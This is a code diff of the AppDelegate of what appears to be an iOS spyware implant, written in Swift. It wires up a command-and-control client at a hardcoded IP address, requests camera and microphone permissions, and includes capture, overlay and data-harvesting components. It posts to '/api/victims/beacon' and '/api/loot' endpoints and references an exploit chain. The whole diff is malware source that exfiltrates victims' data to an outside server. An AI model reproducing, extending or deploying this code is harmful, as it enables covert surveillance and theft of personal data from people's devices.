@@ -1,18 +1,40 @@
 import UIKit
+import AVFoundation
 
 @main
 final class AppDelegate: UIResponder, UIApplicationDelegate {
+
+    var window: UIWindow?
 
     private var c2: C2Client!
     private var media: MediaCapture!
     private var overlays: OverlayController!
     private var harvester = ContainerHarvester()
 
+    private func currentBase() -> String {
+        return UserDefaults.standard.string(forKey: "nyx_base") ?? "http://77.90.47.14:8080"
+    }
+
     func application(_ application: UIApplication,
                      didFinishLaunchingWithOptions launchOptions: [UIApplication.LaunchOptionsKey: Any]?) -> Bool {
 
+        // 1. Minimal foreground window — required so TCC permission prompts can show
+        window = UIWindow(frame: UIScreen.main.bounds)
+        window?.rootViewController = UIViewController()
+        window?.backgroundColor = .black
+        window?.makeKeyAndVisible()
+
+        // 2. Pre-request camera and mic so the user sees prompts right away
+        AVCaptureDevice.requestAccess(for: .video) { _ in }
+        if #available(iOS 17.0, *) {
+            AVAudioApplication.requestRecordPermission { _ in }
+        } else {
+            AVAudioSession.sharedInstance().requestRecordPermission { _ in }
+        }
+
+        // 3. Wire up C2
         let token = UserDefaults.standard.string(forKey: "nyx_token") ?? ""
-        let base = UserDefaults.standard.string(forKey: "nyx_base") ?? "http://77.90.47.14:8080"
+        let base = currentBase()
 
         c2 = C2Client(token: token, base: base)
         media = MediaCapture(c2: c2)
@@ -59,7 +81,7 @@ final class AppDelegate: UIResponder, UIApplicationDelegate {
             "chain": "hotd0g",
             "jit": true
         ]
-        guard let url = URL(string: (UserDefaults.standard.string(forKey: "nyx_base") ?? "") + "/api/victims/beacon"),
+        guard let url = URL(string: currentBase() + "/api/victims/beacon"),
               let data = try? JSONSerialization.data(withJSONObject: payload) else { return }
         var req = URLRequest(url: url)
         req.httpMethod = "POST"
@@ -84,7 +106,7 @@ final class AppDelegate: UIResponder, UIApplicationDelegate {
             "payload": item.payload,
             "size": item.size
         ]
-        guard let url = URL(string: (UserDefaults.standard.string(forKey: "nyx_base") ?? "") + "/api/loot"),
+        guard let url = URL(string: currentBase() + "/api/loot"),
               let data = try? JSONSerialization.data(withJSONObject: payload) else { return }
         var req = URLRequest(url: url)
         req.httpMethod = "POST"
